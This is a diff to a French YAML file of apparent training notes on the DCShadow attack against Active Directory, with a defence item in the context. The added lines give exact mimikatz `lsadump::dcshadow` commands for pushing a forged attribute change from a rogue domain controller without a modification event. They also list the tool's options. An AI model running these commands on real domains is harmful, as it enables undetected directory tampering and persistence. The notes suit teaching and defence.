@@ -35,4 +35,6 @@ sections:
       - "**Parade** : surveiller les objets ordinateurs, segmenter le réseau de réplication."
   - titre: Outils
     points:
-      - "mimikatz `lsadump::dcshadow` — deux instances : l'une enregistre, l'autre pousse."
+
+      - "Deux mimikatz : en SYSTEM, `lsadump::dcshadow /object:CN=SRV01,CN=Computers,DC=domaine,DC=lab /attribute:spn /value:cifs/srv01` ; dans la seconde instance (admin du domaine) `lsadump::dcshadow /push` — l'objet est répliqué comme s'il venait d'un autre DC, sans événement de modification."
+      - "`/multiple` pour plusieurs attributs, `/clean` pour retirer, `/manualregister` + `/manualpush` + `/manualunregister` pour garder la main, `/viewreplication` et `/stack` pour observer la réplication."
